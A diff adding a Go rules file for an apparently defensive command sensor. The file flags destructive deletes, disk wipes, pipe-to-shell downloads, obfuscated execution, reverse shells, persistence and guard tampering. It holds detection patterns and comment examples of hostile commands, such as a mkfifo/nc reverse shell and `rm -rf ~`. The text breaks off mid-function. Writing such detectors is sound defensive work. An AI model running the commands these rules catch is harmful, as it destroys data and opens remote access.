@@ -1,0 +1,1281 @@
+// SPDX-FileCopyrightText: 2026 The AIAIOWE authors
+// SPDX-License-Identifier: AGPL-3.0-only
+
+package rules
+
+import (
+	"path"
+	"regexp"
+	"slices"
+	"strings"
+
+	"github.com/aiaiowe/sensor/internal/shell"
+)
+
+// bashFacts is what the shell rules found in one command line.
+type bashFacts struct {
+	ids   []string
+	hosts []string
+	// visible is the command without message text (commit messages, search
+	// patterns, documents written by here-doc), for the text rules.
+	visible string
+}
+
+func (f *bashFacts) add(id string) {
+	if !slices.Contains(f.ids, id) {
+		f.ids = append(f.ids, id)
+	}
+}
+
+// inspectBash judges a command line. cwd is the session's directory. If the
+// line cannot be parsed the raw text is matched instead, which errs on the
+// side of a block.
+func inspectBash(cmd, cwd string, protected *regexp.Regexp) bashFacts {
+	var f bashFacts
+	cmds, err := shell.Parse(cmd)
+	if err != nil {
+		f.visible = cmd
+		f.rawText(cmd)
+		if reForcePush.MatchString(cmd) && protected.MatchString(cmd) {
+			f.add(BashForcePush)
+		}
+		f.hosts = textHosts(cmd)
+		return f
+	}
+	byPipe := map[int][]*shell.Command{}
+	for i := range cmds {
+		byPipe[cmds[i].Pipe] = append(byPipe[cmds[i].Pipe], &cmds[i])
+	}
+	var vis strings.Builder
+	for i := range cmds {
+		c := &cmds[i]
+		in := judge{f: &f, c: c, cwd: cwd, pipes: byPipe}
+		in.destructive()
+		in.disk()
+		in.infra()
+		in.runsUnknownCode()
+		in.reverseShell()
+		in.hostChanges()
+		in.guard()
+		in.credentialCommands()
+		in.uploads()
+		in.gitPush(protected)
+		words := in.visibleWords()
+		for _, w := range words {
+			vis.WriteByte(' ')
+			vis.WriteString(w)
+			// Quoted code or an unknown program's argument: match the text.
+			if strings.ContainsAny(w, " \n;(") {
+				f.rawText(w)
+			}
+		}
+		vis.WriteString(" ;")
+		for _, h := range commandHosts(c, words) {
+			f.hosts = appendUnique(f.hosts, h)
+		}
+	}
+	downloadThenRun(&f, cmds)
+	f.visible = vis.String()
+	if strings.Contains(cmd, ":(){") || reForkBomb.MatchString(cmd) {
+		f.add(BashDestructive)
+	}
+	return f
+}
+
+// rawText applies the text patterns, for code in other languages and
+// command lines that do not parse.
+func (f *bashFacts) rawText(s string) {
+	if reRmRF.MatchString(s) && reRmTarget.MatchString(s) || reCodeDelete.MatchString(s) && reCodeHome.MatchString(s) {
+		f.add(BashDestructive)
+	}
+	if reDiskWipe.MatchString(s) {
+		f.add(BashDiskWipe)
+	}
+	if rePipeShell.MatchString(s) {
+		f.add(BashPipeToShell)
+	}
+	if reCodeRevShell.MatchString(s) {
+		f.add(BashReverseShell)
+	}
+}
+
+var (
+	reForkBomb = regexp.MustCompile(`\b(\w+)\s*\(\)\s*\{\s*(\w+)\s*\|\s*(\w+)\s*&\s*\}\s*;`)
+	// Deletes in Python, Node, Ruby and Perl one-liners, with a home or root target.
+	reCodeDelete = regexp.MustCompile(`\brmtree\b|\brm_rf?\b|\bremove_tree\b|\brm(?:dir)?(?:Sync)?\(|\bFileUtils\.rm|\brimraf\b`)
+	reCodeHome   = regexp.MustCompile(`expanduser|\bPath\.home\(|homedir\(|Dir\.home|\bENV\W+HOME\b|\benviron\W+HOME\b|env\.HOME\b|['"](?:/|~/?|/Users/[^/'"]+/?|/home/[^/'"]+/?)['"]`)
+	// A socket wired to a shell, in any language.
+	reCodeRevShell = regexp.MustCompile(`(?s)\bsocket\b.*(?:\bdup2\b|pty\.spawn|/bin/(?:ba|z)?sh\b)|\bfsockopen\b.*\b(?:exec|shell_exec|proc_open)\b|\bnet\.(?:connect|Socket)\b.*(?:/bin/(?:ba|z)?sh\b)`)
+	reDecode       = regexp.MustCompile(`\bb64decode\b|\bfromhex\b|\bunhexlify\b|Buffer\.from\([^)]*base64|\batob\(|\bdecode64\b|\bdecode_base64\b|\bmarshal\.loads\b|\bzlib\.decompress\b`)
+	reExec         = regexp.MustCompile(`\bexec\s*\(|\beval\s*\(|\beval\b|os\.system|subprocess|child_process|\bexecSync\b|\bnew Function\b`)
+)
+
+type judge struct {
+	f     *bashFacts
+	c     *shell.Command
+	cwd   string
+	pipes map[int][]*shell.Command
+}
+
+// before returns the commands earlier in the same pipeline.
+func (j *judge) before() []*shell.Command {
+	var out []*shell.Command
+	for _, p := range j.pipes[j.c.Pipe] {
+		if p.Stage < j.c.Stage {
+			out = append(out, p)
+		}
+	}
+	return out
+}
+
+func anyCmd(cs []*shell.Command, ok func(*shell.Command) bool) bool {
+	return slices.ContainsFunc(cs, ok)
+}
+
+// feeds reports whether ok holds for a command whose output c receives, by
+// pipe or by substitution.
+func (j *judge) feeds(ok func(*shell.Command) bool) bool {
+	if anyCmd(j.before(), ok) {
+		return true
+	}
+	for _, s := range j.c.Subs {
+		if anyCmd(j.pipes[s], ok) {
+			return true
+		}
+	}
+	return false
+}
+
+func operands(c *shell.Command) []shell.Word {
+	var out []shell.Word
+	flags := true
+	for i, a := range c.Args {
+		if i == 0 || a.Text == shell.XArgs {
+			continue
+		}
+		if flags && a.Text == "--" {
+			flags = false
+			continue
+		}
+		if flags && strings.HasPrefix(a.Text, "-") && a.Text != "-" {
+			continue
+		}
+		out = append(out, a)
+	}
+	return out
+}
+
+func texts(ws []shell.Word) []string {
+	out := make([]string, len(ws))
+	for i, w := range ws {
+		out[i] = w.Text
+	}
+	return out
+}
+
+// shortFlag reports whether a single-dash cluster holds letter.
+func shortFlag(c *shell.Command, letters string) bool {
+	for _, a := range c.Args {
+		if len(a.Text) > 1 && a.Text[0] == '-' && a.Text[1] != '-' && strings.ContainsAny(a.Text[1:], letters) {
+			return true
+		}
+	}
+	return false
+}
+
+func hasPrefix(c *shell.Command, ps ...string) bool {
+	for i, a := range c.Args {
+		if i == 0 {
+			continue
+		}
+		for _, p := range ps {
+			if strings.HasPrefix(a.Text, p) {
+				return true
+			}
+		}
+	}
+	return false
+}
+
+// ---- destructive deletes ----
+
+// systemDirs must never be deleted whole. Their subdirectories may be.
+var systemDirs = []string{"/bin", "/boot", "/dev", "/etc", "/home", "/lib", "/lib64", "/opt", "/proc", "/root", "/sbin", "/srv", "/sys", "/usr", "/var",
+	"/usr/bin", "/usr/lib", "/usr/local", "/usr/sbin", "/usr/share", "/var/lib", "/var/log",
+	"/users", "/applications", "/library", "/system", "/volumes", "/private", "/cores", "/mnt", "/media",
+	"c:", "c:/windows", "c:/users", "c:/program files"}
+
+// homeDirs are the parts of a home folder that hold a person's own work and
+// identity.
+var homeDirs = []string{"documents", "desktop", "downloads", "pictures", "photos", "movies", "videos", "music", "library", "public",
+	"projects", "src", "code", "dev", "work", "repos", "git", "go",
+	".ssh", ".gnupg", ".aws", ".kube", ".config", ".local", ".claude", ".docker", ".password-store", ".aiaiowe"}
+
+var reHomePath = regexp.MustCompile(`^(?:/users/[^/]+|/home/[^/]+|/root|c:/users/[^/]+)(/|$)`)
+
+// normal turns a path into a lower-case, clean form in which any home
+// folder is "~". known is false for a relative path with no known base.
+func normal(p, dir, cwd string) (string, bool) {
+	p = shell.Join(dir, p)
+	if !strings.HasPrefix(p, "/") && !strings.HasPrefix(p, "~") && !strings.HasPrefix(p, "$") && !reDrive.MatchString(p) {
+		if cwd == "" {
+			return path.Clean(p), false
+		}
+		p = cwd + "/" + p
+	}
+	p = strings.ToLower(strings.ReplaceAll(p, `\`, "/"))
+	for _, h := range []string{"$env:userprofile", "%userprofile%", "$home"} {
+		if r, ok := strings.CutPrefix(p, h); ok {
+			p = "~" + r
+		}
+	}
+	if u, rest, _ := strings.Cut(p, "/"); strings.HasPrefix(u, "~") && len(u) > 1 {
+		p = "~/" + rest // ~user
+	}
+	home := strings.HasPrefix(p, "~")
+	if home {
+		p = "/home/me" + p[1:]
+	}
+	p = path.Clean(p)
+	if r, ok := strings.CutPrefix(p, "/private/"); ok && (strings.HasPrefix(r, "etc") || strings.HasPrefix(r, "var") || strings.HasPrefix(r, "tmp")) {
+		p = "/" + r
+	}
+	if m := reHomePath.FindString(p); m != "" {
+		p = strings.TrimSuffix("~/"+p[len(m):], "/")
+	}
+	return p, true
+}
+
+var reDrive = regexp.MustCompile(`^[A-Za-z]:`)
+
+// protectedPath reports whether deleting p, with everything under it, would
+// destroy a home folder, a system directory or the project itself.
+func protectedPath(w shell.Word, dir, cwd string) bool {
+	p, known := normal(w.Text, dir, cwd)
+	base, last := path.Dir(p), path.Base(p)
+	all := last == "*" || last == ".*" || last == "{*,.*}" || last == "**"
+	if !known {
+		return p == "." || p == ".." || strings.HasPrefix(p, "../") && strings.Trim(p, "./*") == "" || all && base == "."
+	}
+	if all && (w.Glob || strings.Contains(last, "{")) {
+		p = base
+	}
+	if p == "/" || p == "~" {
+		return true
+	}
+	if slices.Contains(systemDirs, strings.TrimSuffix(p, "/")) {
+		return true
+	}
+	inHome := path.Dir(p) == "~"
+	if inHome && slices.Contains(homeDirs, path.Base(p)) {
+		return true
+	}
+	if w.Glob && !all { // ~/Doc*, /e*
+		for _, d := range systemDirs {
+			if ok, _ := path.Match(p, d); ok {
+				return true
+			}
+		}
+		if inHome {
+			for _, d := range homeDirs {
+				if ok, _ := path.Match(path.Base(p), d); ok {
+					return true
+				}
+			}
+		}
+	}
+	// The project directory, or one above it.
+	if cwd != "" {
+		c, _ := normal(cwd, "", "")
+		if !strings.HasPrefix(c, "/tmp") && !strings.HasPrefix(c, "/var/folders") && (c == p || strings.HasPrefix(c, p+"/")) {
+			return true
+		}
+	}
+	return false
+}
+
+func (j *judge) protects(ws []shell.Word) bool {
+	return slices.ContainsFunc(ws, func(w shell.Word) bool { return protectedPath(w, j.c.Dir, j.cwd) })
+}
+
+func (j *judge) destructive() {
+	c := j.c
+	// rm in any position: `echo rm -rf ~` is the documented harmless check,
+	// and an unknown wrapper must not hide the command behind it.
+	for i, a := range c.Args {
+		if j.isSearch() {
+			break
+		}
+		if n := path.Base(a.Text); n != "rm" && n != "srm" && n != "grm" || i > 0 && ownRm(c, i) {
+			continue
+		}
+		rm := shell.Command{Args: c.Args[i:], Dir: c.Dir}
+		if !shortFlag(&rm, "rR") && !rm.Has("--recursive") {
+			continue
+		}
+		if j.protects(operands(&rm)) || rm.Has("--no-preserve-root") {
+			j.f.add(BashDestructive)
+		}
+		if rm.Has(shell.XArgs) && anyCmd(j.before(), func(p *shell.Command) bool {
+			if n := p.Name(); n != "find" && n != "ls" && n != "echo" && n != "printf" {
+				return false
+			}
+			b := judge{c: p, cwd: j.cwd}
+			return b.protects(findRoots(p)) && !narrowed(p)
+		}) {
+			j.f.add(BashDestructive)
+		}
+		for _, o := range operands(&rm) {
+			if p, _ := normal(o.Text, c.Dir, j.cwd); path.Base(p) == ".git" {
+				j.f.add(BashDataLoss)
+			}
+		}
+	}
+	ops := operands(c)
+	switch c.Name() {
+	case "find", "fd", "gfind":
+		del := c.Has("-delete")
+		for i, a := range c.Args {
+			if (a.Text == "-exec" || a.Text == "-execdir" || a.Text == "-ok") && i+1 < len(c.Args) {
+				switch path.Base(c.Args[i+1].Text) {
+				case "rm", "shred", "unlink":
+					del = true
+				}
+			}
+		}
+		if del && !narrowed(c) && j.protects(findRoots(c)) {
+			j.f.add(BashDestructive)
+		}
+	case "shred", "srm":
+		if j.protects(ops) {
+			j.f.add(BashDestructive)
+		}
+	case "rsync", "robocopy":
+		if (hasPrefix(c, "--delete") || c.Has("/MIR", "/mir")) && len(ops) > 0 && j.protects(ops[len(ops)-1:]) {
+			j.f.add(BashDestructive)
+		}
+	case "mv":
+		if len(ops) > 1 && j.protects(ops[:len(ops)-1]) {
+			j.f.add(BashDestructive)
+		}
+	case "chmod", "chown", "chgrp":
+		if (shortFlag(c, "R") || c.Has("--recursive")) && len(ops) > 1 && j.protects(ops[1:]) {
+			j.f.add(BashDestructive)
+		}
+	case "remove-item", "ri", "rd", "rmdir", "del", "erase":
+		flags := strings.ToLower(c.Text())
+		if strings.Contains(flags, "-rec") || strings.Contains(flags, " -r ") || strings.Contains(flags, "/s") {
+			if j.protects(ops) {
+				j.f.add(BashDestructive)
+			}
+		}
+	case "git":
+		if sub, _ := gitSub(c); sub == "clean" && shortFlag(c, "f") && (c.Dir == "~" || slices.Contains(texts(ops), "~")) {
+			j.f.add(BashDestructive)
+		}
+	}
+}
+
+// ownRm reports whether the rm at Args[i] is a subcommand of another
+// program: `git rm -r --cached .` and `docker rm` delete no files here.
+func ownRm(c *shell.Command, i int) bool {
+	switch c.Name() {
+	case "aws", "gsutil", "rclone":
+		return true
+	case "git", "docker", "podman", "npm", "pnpm", "yarn", "bun", "hg", "svn", "conda", "brew", "kubectl", "gcloud", "helm":
+		return i == 1 || i == 2 && c.Args[1].Text != "run" && c.Args[1].Text != "exec"
+	}
+	return false
+}
+
+// findRoots returns find's starting points.
+func findRoots(c *shell.Command) []shell.Word {
+	var out []shell.Word
+	for _, a := range c.Args[1:] {
+		if strings.HasPrefix(a.Text, "-") || a.Text == "(" || a.Text == "!" {
+			if len(out) > 0 {
+				break
+			}
+			continue
+		}
+		out = append(out, a)
+	}
+	if len(out) == 0 {
+		out = []shell.Word{{Text: "."}}
+	}
+	return out
+}
+
+// narrowed reports whether find selects by name, age or the like, which
+// makes `find . -name '*.pyc' -delete` ordinary housekeeping.
+func narrowed(c *shell.Command) bool {
+	for i, a := range c.Args {
+		switch a.Text {
+		case "-name", "-iname", "-path", "-ipath", "-regex", "-iregex", "-wholename":
+			if i+1 < len(c.Args) && strings.Trim(c.Args[i+1].Text, "*./") != "" {
+				return true
+			}
+		case "-mtime", "-mmin", "-atime", "-ctime", "-empty", "-size", "-newer":
+			return true
+		}
+	}
+	return false
+}
+
+// ---- disks ----
+
+var reDiskDev = regexp.MustCompile(`^/dev/(?:sd|nvme|r?disk|hd|vd|xvd|mmcblk|mapper/|dm-)`)
+
+func (j *judge) disk() {
+	c := j.c
+	for _, r := range c.Redirs {
+		if strings.Contains(r.Op, ">") && reDiskDev.MatchString(r.Target.Text) {
+			j.f.add(BashDiskWipe)
+		}
+	}
+	name := c.Name()
+	disk := slices.ContainsFunc(operands(c), func(w shell.Word) bool { return reDiskDev.MatchString(w.Text) })
+	hit := false
+	switch {
+	case name == "mkfs" || strings.HasPrefix(name, "mkfs.") || strings.HasPrefix(name, "newfs"):
+		hit = true
+	case name == "dd":
+		hit = hasPrefix(c, "of=/dev/") && !c.Has("of=/dev/null", "of=/dev/stdout", "of=/dev/stderr")
+	case name == "diskutil":
+		for _, a := range c.Args[1:] {
+			switch strings.ToLower(a.Text) {
+			case "erasedisk", "erasevolume", "reformat", "partitiondisk", "secureerase", "zerodisk", "randomdisk", "deletecontainer", "deletevolume":
+				hit = true
+			}
+		}
+	case name == "wipefs":
+		hit = shortFlag(c, "a") || c.Has("--all")
+	case name == "sgdisk":
+		hit = shortFlag(c, "Zo") || c.Has("--zap-all", "--clear")
+	case name == "parted" || name == "sfdisk" || name == "fdisk":
+		hit = c.Has("mklabel", "mktable", "--delete", "rm") && disk
+	case name == "blkdiscard" || name == "badblocks" && shortFlag(c, "w"):
+		hit = true
+	case name == "cryptsetup":
+		hit = c.Has("luksFormat", "luksErase", "erase")
+	case name == "shred" || name == "tee":
+		hit = disk
+	case name == "cp":
+		ops := operands(c)
+		hit = len(ops) > 1 && reDiskDev.MatchString(ops[len(ops)-1].Text)
+	case name == "format" || name == "format.com":
+		hit = len(c.Args) > 1 && reDrive.MatchString(c.Args[1].Text)
+	case name == "format-volume" || name == "clear-disk":
+		hit = true
+	}
+	if hit {
+		j.f.add(BashDiskWipe)
+	}
+}
+
+// ---- infrastructure and data ----
+
+var reDropSQL = regexp.MustCompile(`(?i)\bdrop\s+(?:database|schema)\b|\btruncate\s+table\b|\bdrop\s+table\b`)
+
+func (j *judge) infra() {
+	c := j.c
+	t := " " + c.Text() + " "
+	has := func(subs ...string) bool {
+		for _, s := range subs {
+			if !strings.Contains(t, " "+s+" ") {
+				return false
+			}
+		}
+		return true
+	}
+	hit := false
+	switch c.Name() {
+	case "terraform", "tofu", "pulumi", "cdk", "terragrunt":
+		hit = c.Has("destroy", "-destroy")
+	case "kubectl", "oc":
+		hit = c.Has("delete") && (c.Has("ns", "namespace", "namespaces", "--all", "-A", "pv", "pvc", "crd") || hasPrefix(c, "ns/", "namespace/"))
+	case "helm":
+		hit = c.Has("uninstall", "delete")
+	case "aws":
+		hit = has("s3 rb") || c.Has("rm") && c.Has("s3") && c.Has("--recursive") || c.Has("delete-bucket", "delete-stack", "delete-db-instance",
+			"delete-db-cluster", "terminate-instances", "delete-table", "delete-user", "schedule-key-deletion", "delete-trail", "stop-logging")
+	case "gcloud", "az", "oci", "doctl", "flyctl", "fly", "heroku":
+		hit = c.Has("delete", "destroy", "apps:destroy", "terminate", "pg:reset")
+	case "gsutil":
+		hit = c.Has("rb") || c.Has("rm") && shortFlag(c, "rR")
+	case "gh":
+		hit = has("repo delete") || has("release delete") || c.Has("-X") && c.Has("DELETE") || c.Has("--method") && c.Has("DELETE") || c.Has("-XDELETE")
+	case "docker", "podman":
+		hit = c.Has("prune") && (c.Has("--volumes") || has("volume prune")) || has("volume rm") || c.Has("down") && c.Has("-v", "--volumes")
+	case "docker-compose":
+		hit = c.Has("down") && c.Has("-v", "--volumes")
+	case "dropdb", "vssadmin", "wbadmin":
+		hit = c.Name() == "dropdb" || c.Has("delete", "Delete")
+	case "tmutil":
+		hit = c.Has("delete", "deletelocalsnapshots", "disable")
+	case "zfs", "zpool", "lvremove", "vgremove":
+		hit = c.Has("destroy") || strings.HasSuffix(c.Name(), "remove")
+	case "redis-cli":
+		hit = strings.Contains(strings.ToLower(t), "flushall") || strings.Contains(strings.ToLower(t), "flushdb")
+	case "psql", "mysql", "mariadb", "sqlite3", "sqlcmd", "clickhouse-client", "mongosh", "mongo":
+		hit = reDropSQL.MatchString(t) || reDropSQL.MatchString(c.Heredoc) || strings.Contains(t, "dropDatabase") ||
+			j.feeds(func(p *shell.Command) bool { return reDropSQL.MatchString(p.Text()) })
+	case "npm", "pnpm", "yarn":
+		hit = c.Has("unpublish")
+	}
+	if hit {
+		j.f.add(BashDataLoss)
+	}
+}
+
+// ---- code from elsewhere ----
+
+func isDownload(c *shell.Command) bool {
+	switch c.Name() {
+	case "curl", "wget", "fetch", "http", "https", "aria2c", "iwr", "irm", "invoke-webrequest", "invoke-restmethod":
+		return true
+	}
+	return false
+}
+
+func isDecoder(c *shell.Command) bool {
+	switch c.Name() {
+	case "base64", "gbase64", "base32":
+		return shortFlag(c, "dD") || c.Has("--decode")
+	case "xxd":
+		return shortFlag(c, "r")
+	case "openssl":
+		return c.Has("-d")
+	case "uudecode":
+		return true
+	case "tr":
+		return c.Has("A-Za-z", "a-zA-Z", "[A-Za-z]")
+	case "rev":
+		return true
+	}
+	return false
+}
+
+// interpreters run their standard input when given no script or -c/-e code.
+var interpreters = []string{"python", "python2", "python3", "node", "deno", "bun", "perl", "ruby", "php", "osascript", "pwsh", "powershell", "iex", "invoke-expression"}
+
+func isInterpreter(name string) bool {
+	return slices.Contains(interpreters, name) || strings.HasPrefix(name, "python3.")
+}
+
+// runsInput reports whether c executes what it is given on standard input.
+func runsInput(c *shell.Command) bool {
+	if c.RunsStdin() && c.Name() != "ssh" {
+		return true
+	}
+	if !isInterpreter(c.Name()) {
+		return false
+	}
+	return len(c.Args) == 1 || c.Args[1].Text == "-"
+}
+
+func (j *judge) runsUnknownCode() {
+	c := j.c
+	if runsInput(c) {
+		if anyCmd(j.before(), isDownload) {
+			j.f.add(BashPipeToShell)
+		}
+		if anyCmd(j.before(), isDecoder) {
+			j.f.add(BashObfuscated)
+		}
+	}
+	// sh -c "$(curl ...)", eval "$(curl ...)", bash <(curl ...), . <(curl ...)
+	name := c.Name()
+	if name == "eval" || name == "source" || name == "." || shell.IsShell(name) || isInterpreter(name) {
+		for _, s := range c.Subs {
+			if anyCmd(j.pipes[s], isDownload) {
+				j.f.add(BashPipeToShell)
+			}
+			if anyCmd(j.pipes[s], isDecoder) {
+				j.f.add(BashObfuscated)
+			}
+		}
+	}
+	// $(echo ... | base64 -d) as the command itself.
+	if len(c.Args) > 0 && strings.HasPrefix(c.Args[0].Text, "$(") {
+		for _, s := range c.Subs {
+			if anyCmd(j.pipes[s], isDecoder) {
+				j.f.add(BashObfuscated)
+			}
+		}
+	}
+	if isInterpreter(name) {
+		code := c.Text() + "\n" + c.Heredoc
+		if reDecode.MatchString(code) && reExec.MatchString(code) {
+			j.f.add(BashObfuscated)
+		}
+		if name == "pwsh" || name == "powershell" {
+			for _, a := range c.Args[1:] {
+				if l := strings.ToLower(a.Text); l == "-enc" || l == "-e" || l == "-ec" || strings.HasPrefix(l, "-encodedc") {
+					j.f.add(BashObfuscated)
+				}
+			}
+		}
+		j.f.rawText(c.Heredoc)
+	}
+}
+
+// downloadThenRun finds a file that one command downloads and a later one
+// on the same line runs.
+func downloadThenRun(f *bashFacts, cmds []shell.Command) {
+	var files []string
+	for i := range cmds {
+		c := &cmds[i]
+		if isDownload(c) {
+			for k, a := range c.Args {
+				t := a.Text
+				switch {
+				case (t == "-o" || t == "--output" || t == "--output-document" || t == "-O" && c.Name() == "wget" || strings.HasPrefix(t, "-") && !strings.HasPrefix(t, "--") && strings.HasSuffix(t, "o")) && k+1 < len(c.Args):
+					files = append(files, path.Base(c.Args[k+1].Text))
+				case strings.Contains(t, "://") && (c.Name() == "wget" || shortFlag(c, "O") || c.Has("--remote-name")):
+					files = append(files, path.Base(t))
+				}
+			}
+			for _, r := range c.Redirs {
+				if strings.Contains(r.Op, ">") {
+					files = append(files, path.Base(r.Target.Text))
+				}
+			}
+			continue
+		}
+		if len(files) == 0 || len(c.Args) == 0 {
+			continue
+		}
+		ran := c.Args[0].Text
+		if n := c.Name(); shell.IsShell(n) || isInterpreter(n) || n == "source" || n == "." {
+			ran = ""
+			if ops := operands(c); len(ops) > 0 {
+				ran = ops[0].Text
+			}
+		} else if !strings.Contains(ran, "/") {
+			ran = ""
+		}
+		if ran != "" && slices.Contains(files, path.Base(ran)) && path.Base(ran) != "null" {
+			f.add(BashDownloadRun)
+		}
+	}
+}
+
+// ---- reverse shells ----
+
+func (j *judge) reverseShell() {
+	c := j.c
+	devTCP := slices.ContainsFunc(c.Redirs, func(r shell.Redir) bool {
+		return strings.HasPrefix(r.Target.Text, "/dev/tcp/") || strings.HasPrefix(r.Target.Text, "/dev/udp/")
+	})
+	name := c.Name()
+	hit := false
+	switch {
+	case devTCP:
+		// `exec 5<>/dev/tcp/...` and `sh -i >& /dev/tcp/...`; a bare
+		// `echo > /dev/tcp/db/5432` is a port check.
+		hit = shell.IsShell(name) || name == "exec" || name == ""
+		hit = hit && !loopbackTCP(c)
+	case name == "nc" || name == "ncat" || name == "netcat":
+		hit = shortFlag(c, "ec") || hasPrefix(c, "--exec", "--sh-exec") || runsShellAfter(j)
+	case name == "socat":
+		t := strings.ToLower(c.Text())
+		hit = (strings.Contains(t, "exec:") || strings.Contains(t, "system:")) && (strings.Contains(t, "tcp") || strings.Contains(t, "openssl") || strings.Contains(t, "udp"))
+	case isInterpreter(name):
+		hit = reCodeRevShell.MatchString(c.Text() + "\n" + c.Heredoc)
+	}
+	if hit {
+		j.f.add(BashReverseShell)
+	}
+}
+
+func loopbackTCP(c *shell.Command) bool {
+	for _, r := range c.Redirs {
+		if p := strings.Split(r.Target.Text, "/"); len(p) > 3 && p[1] == "dev" && !isLoopback(p[3]) {
+			return false
+		}
+	}
+	return true
+}
+
+// runsShellAfter spots `mkfifo f; cat f | sh -i 2>&1 | nc host 1 > f`.
+func runsShellAfter(j *judge) bool {
+	return anyCmd(j.before(), func(p *shell.Command) bool { return shell.IsShell(p.Name()) })
+}
+
+// ---- changes to the machine ----
+
+// writes lists the files c creates or changes, normalised.
+func (j *judge) writes() []string {
+	c := j.c
+	var ws []shell.Word
+	for _, r := range c.Redirs {
+		if strings.Contains(r.Op, ">") {
+			ws = append(ws, r.Target)
+		}
+	}
+	ops := operands(c)
+	switch c.Name() {
+	case "tee", "truncate", "touch", "nano", "vim", "vi", "ed", "chattr", "patch":
+		ws = append(ws, ops...)
+	case "sed", "gsed", "perl":
+		if shortFlag(c, "i") || hasPrefix(c, "--in-place") {
+			ws = append(ws, ops...)
+		}
+	case "cp", "mv", "install", "ln", "rsync", "scp":
+		if len(ops) > 0 {
+			dst := ops[len(ops)-1]
+			ws = append(ws, dst)
+			for _, o := range ops[:len(ops)-1] {
+				ws = append(ws, shell.Word{Text: dst.Text + "/" + path.Base(o.Text)})
+			}
+			if c.Name() == "mv" {
+				ws = append(ws, ops...)
+			}
+		}
+	case "rm", "unlink", "shred", "chmod", "chown", "chflags":
+		ws = append(ws, ops...)
+	case "dd":
+		for _, a := range c.Args {
+			if f, ok := strings.CutPrefix(a.Text, "of="); ok {
+				ws = append(ws, shell.Word{Text: f})
+			}
+		}
+	}
+	var out []string
+	for _, w := range ws {
+		p, _ := normal(w.Text, c.Dir, j.cwd)
+		out = append(out, p)
+	}
+	return out
+}
+
+var (
+	rePersistPath = regexp.MustCompile(`^~/\.(?:bashrc|bash_profile|bash_login|bash_logout|profile|zshrc|zshenv|zprofile|zlogin|zlogout|xprofile|xinitrc|config/fish/config\.fish|config/autostart/.*|config/systemd/user/.*|ssh/(?:rc|config|authorized_keys\d?))$` +
+		`|^~/library/launchagents(?:/|$)|^/library/launch(?:agents|daemons)(?:/|$)|^/etc/(?:cron[^/]*(?:/|$)|systemd/system/|init\.d/|rc\.local|profile(?:\.d/|$)|bash\.bashrc|zshrc|zshenv|ld\.so\.preload|xdg/autostart/)|^/var/spool/cron|(?:^|/)\.git/hooks/[^/]*[^/.]$|(?:^|/)\.git/config$`)
+	rePrivPath  = regexp.MustCompile(`^/etc/(?:sudoers(?:\.d(?:/|$)|$)|passwd$|shadow$|group$|gshadow$|pam\.d/|security/|ssh/sshd_config)`)
+	reGuardPath = regexp.MustCompile(`^~/\.aiaiowe(?:/|$)|/managed-settings\.json$|/managed-settings\.d(?:/|$)|^/etc/claude-code(?:/|$)|^/library/application support/claudecode(?:/|$)|^/usr/local/bin/aiaiowe-|^/usr/local/libexec/aiaiowe(?:/|$)|uk\.aiaiowe\.[^/]*\.plist$|/aiaiowe-(?:sensor|kernel)[^/]*\.service$|^/etc/tetragon(?:/|$)`)
+	reAgentPath = regexp.MustCompile(`(?:^|/)\.claude/settings(?:\.local)?\.json$|^~/\.claude\.json$|(?:^|/)\.mcp\.json$`)
+)
+
+// pathRules checks a file about to be written, by a command or an edit tool.
+func pathRules(p string) string {
+	switch {
+	case reGuardPath.MatchString(p):
+		return GuardTamper
+	case rePrivPath.MatchString(p):
+		return HostPrivilege
+	case rePersistPath.MatchString(p):
+		return HostPersistence
+	case reAgentPath.MatchString(p):
+		return GuardAgentSettings
+	}
+	return ""
+}
+
+func (j *judge) hostChanges() {
+	c := j.c
+	for _, p := range j.writes() {
+		if id := pathRules(p); id != "" {
+			j.f.add(id)
+		}
+	}
+	add := j.f.add
+	switch c.Name() {
+	case "crontab":
+		if !c.Has("-l") {
+			add(HostPersistence)
+		}
+	case "at", "batch":
+		if len(c.Args) > 1 && !c.Has("-l") {
+			add(HostPersistence)
+		}
+	case "launchctl":
+		if c.Has("load", "bootstrap", "enable", "submit") {
+			add(HostPersistence)
+		}
+	case "systemctl":
+		if c.Has("enable", "link") {
+			add(HostPersistence)
+		}
+		if c.Has("stop", "disable", "mask") && hasPrefix(c, "auditd", "firewalld", "ufw", "apparmor", "nftables", "falco", "tetragon", "osquery", "clamav", "fail2ban", "rsyslog") {
+			add(HostDefenceOff)
+		}
+	case "schtasks", "reg":
+		if c.Has("/create", "/Create") || c.Has("add", "ADD") && strings.Contains(strings.ToLower(c.Text()), `currentversion\run`) {
+			add(HostPersistence)
+		}
+	case "osascript":
+		if strings.Contains(strings.ToLower(c.Text()), "login item") {
+			add(HostPersistence)
+		}
+	case "git":
+		if sub, rest := gitSub(c); sub == "config" || sub == "-c" {
+			t := strings.ToLower(strings.Join(rest, " "))
+			for _, k := range []string{"core.hookspath", "core.fsmonitor", "core.sshcommand", "core.pager", "core.editor", "credential.helper", "filter.", "alias."} {
+				// A key alone reads the setting; a value after it writes.
+				if i := strings.Index(t, k); i >= 0 && strings.ContainsAny(strings.TrimSpace(t[i:]), " =") {
+					if k == "alias." && !strings.Contains(t, "!") {
+						continue
+					}
+					add(HostPersistence)
+				}
+			}
+			if strings.Contains(t, "http.sslverify") && strings.Contains(t, "false") {
+				add(HostDefenceOff)
+			}
+		}
+	case "visudo", "useradd", "adduser", "dseditgroup", "chpasswd", "nsenter", "insmod", "modprobe", "kextload", "setcap":
+		add(HostPrivilege)
+	case "passwd":
+		add(HostPrivilege)
+	case "usermod", "gpasswd":
+		add(HostPrivilege)
+	case "dscl":
+		if c.Has("-create", "-append", "-passwd", "create", "append") {
+			add(HostPrivilege)
+		}
+	case "chmod":
+		for _, o := range operands(c) {
+			if reSetuid.MatchString(o.Text) {
+				add(HostPrivilege)
+			}
+			break
+		}
+	case "docker", "podman", "nerdctl":
+		if c.Has("--privileged", "--pid=host") || hostMount(c) {
+			add(HostPrivilege)
+		}
+	case "csrutil":
+		if c.Has("disable", "authenticated-root") {
+			add(HostDefenceOff)
+		}
+	case "spctl":
+		if c.Has("--master-disable", "--global-disable") {
+			add(HostDefenceOff)
+		}
+	case "setenforce":
+		if c.Has("0", "Permissive", "permissive") {
+			add(HostDefenceOff)
+		}
+	case "ufw", "auditctl", "fdesetup":
+		if c.Has("disable", "reset", "-D") || c.Has("-e") && c.Has("0") {
+			add(HostDefenceOff)
+		}
+	case "iptables", "ip6tables", "nft":
+		if c.Has("-F", "--flush") || c.Has("flush") {
+			add(HostDefenceOff)
+		}
+	case "pfctl":
+		if shortFlag(c, "dF") {
